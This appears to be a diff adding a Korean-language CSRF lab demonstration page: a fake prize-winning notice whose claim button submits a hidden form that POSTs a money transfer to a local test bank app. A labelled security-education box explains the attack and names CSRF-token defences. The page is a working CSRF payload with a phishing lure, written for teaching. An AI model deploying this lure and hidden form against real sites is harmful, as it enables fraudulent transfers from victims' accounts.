@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8">
+  <title>경품 이벤트 당첨! - 스타주식뉴스</title>
+  <style>
+    body { font-family: Arial, sans-serif; background: #f5f5f5; margin: 0; padding: 20px; }
+    .container { max-width: 600px; margin: 40px auto; background: #fff; border-radius: 8px; padding: 30px; box-shadow: 0 2px 10px rgba(0,0,0,.1); }
+    h2 { color: #c00; }
+    .prize-box { background: #fff3cd; border: 2px solid #ffc107; border-radius: 8px; padding: 20px; text-align: center; margin: 20px 0; }
+    .btn { background: #dc3545; color: #fff; border: none; padding: 12px 30px; font-size: 16px; border-radius: 6px; cursor: pointer; }
+    .small { font-size: 11px; color: #999; margin-top: 20px; }
+    .warning-box { background: #1a1a2e; color: #ff6b35; border: 2px solid #ff6b35; border-radius: 8px; padding: 15px; margin-top: 30px; font-size: 13px; }
+    .warning-box code { color: #ffd166; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h2>🎉 축하합니다! 경품에 당첨되셨습니다!</h2>
+    <p>귀하는 스타주식뉴스 이벤트 당첨자로 선정되었습니다.<br>
+       경품 수령을 위해 아래 버튼을 클릭해주세요.</p>
+
+    <div class="prize-box">
+      <h3>🏆 1등 당첨!</h3>
+      <p style="font-size:20px;font-weight:bold;color:#c00">에어팟 프로 4세대</p>
+      <p>경품 배송을 위한 정보 확인 버튼을 클릭하세요.</p>
+      <button class="btn" onclick="document.getElementById('attackForm').submit()">경품 수령하기</button>
+    </div>
+
+    <!-- CSRF 공격 폼 - 사용자 눈에 보이지 않음 -->
+    <form id="attackForm" method="POST" action="http://localhost:5000/transfer" style="display:none">
+      <input type="hidden" name="to_account" value="{{ target_account }}">
+      <input type="hidden" name="amount" value="{{ amount }}">
+      <input type="hidden" name="memo" value="경품 처리">
+      <!-- CSRF 토큰 없이 이체 요청이 처리됨 -->
+    </form>
+
+    <p class="small">※ 본 이벤트는 2025년 4월 30일까지 유효합니다. 개인정보 수집·이용에 동의하신 분에 한해 참여 가능합니다.</p>
+
+    <!-- 교육용 설명 박스 -->
+    <div class="warning-box">
+      <strong>⚠ [보안 교육] CSRF 공격 시연</strong><br><br>
+      이 페이지는 공격자의 웹사이트를 모방합니다.<br>
+      "경품 수령하기" 버튼을 누르면 아래 POST 요청이 실행됩니다:<br><br>
+      <code>POST http://localhost:5000/transfer</code><br>
+      <code>to_account = {{ target_account }}</code><br>
+      <code>amount = {{ amount }}</code><br><br>
+      StealthVector Capital 세션이 유지된 브라우저에서 이 버튼을 클릭하면<br>
+      <strong style="color:#ff4444">피해자 계좌에서 {{ amount }}원이 실제로 이체됩니다.</strong><br><br>
+      방어 방법: <code>Flask-WTF</code> 또는 수동 CSRF 토큰 구현
+    </div>
+  </div>
+</body>
+</html>
